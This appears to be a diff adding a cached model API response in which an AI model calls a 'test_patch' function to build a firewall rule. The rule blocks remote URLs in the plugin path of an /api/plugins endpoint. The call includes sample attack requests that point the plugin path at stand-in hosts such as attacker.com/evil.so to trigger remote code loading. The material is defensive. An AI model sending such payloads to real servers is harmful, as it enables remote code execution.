@@ -1,0 +1,118 @@
+{
+ "request_sha256": "fe56d9b3df8da8c09bf1cce166fb09dde5fe4b8eeff3adc9d04c67791fcc7156",
+ "model_requested": "gemini-3.5-flash-lite",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "attack_examples": [
+          {
+           "content_type": "application/json",
+           "target": "/api/plugins",
+           "method": "POST",
+           "body": "{\n  \"name\": \"evilplugin\",\n  \"enabled\": true,\n  \"path\": \"HTTP://attacker.com/evil.so\"\n}"
+          },
+          {
+           "content_type": "application/json",
+           "body": "{\n  \"name\": \"evilplugin\",\n  \"enabled\": true,\n  \"path\": \"https://malicious.net/plugin.so\"\n}",
+           "target": "/api/plugins/evilplugin",
+           "method": "PUT"
+          },
+          {
+           "method": "POST",
+           "target": "/api/plugins/v2",
+           "body": "{\n  \"path\": \"http://evil.com/a.so\"\n}",
+           "content_type": "application/json"
+          }
+         ],
+         "rules": [
+          {
+           "path_match": "route",
+           "conditions": [
+            {
+             "value": "(?i)^https?://",
+             "operator": "rx",
+             "target": "ARGS:path"
+            }
+           ],
+           "path": "/api/plugins",
+           "rationale": "Block custom plugin creation or update with an HTTP/HTTPS remote URL in path to prevent arbitrary shared object download and RCE.",
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ]
+          }
+         ],
+         "spec": {
+          "vuln_class": "other",
+          "capability": "Unauthenticated RCE via remote .so download and plugin.Open",
+          "invariant": "Custom plugin paths must not be remote HTTP URLs",
+          "methods": [
+           "POST",
+           "PUT",
+           "PATCH"
+          ],
+          "surface_scope": "one_route",
+          "input_locations": [
+           "json_body"
+          ],
+          "attacker_inputs": "POST/PUT /api/plugins with path set to an http/https URL",
+          "legitimate_traffic": "Built-in plugins or local filesystem paths (.so)"
+         },
+         "benign_examples": [
+          {
+           "method": "POST",
+           "content_type": "application/json",
+           "target": "/api/plugins",
+           "body": "{\n  \"name\": \"builtin-plugin\",\n  \"enabled\": true\n}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/plugins/myplugin",
+           "body": "{\n  \"name\": \"local-plugin\",\n  \"enabled\": true,\n  \"path\": \"/var/lib/bifrost/plugins/myplugin.so\"\n}",
+           "content_type": "application/json"
+          }
+         ]
+        },
+        "id": "call_2991962982230562855"
+       },
+       "thoughtSignature": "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"
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 21447,
+   "candidatesTokenCount": 542,
+   "totalTokenCount": 22544,
+   "cachedContentTokenCount": 16339,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 21447
+    }
+   ],
+   "cacheTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 16339
+    }
+   ],
+   "thoughtsTokenCount": 555,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "XZkSa6qlN63n7M8PuoK0qQY"
+ }
+}
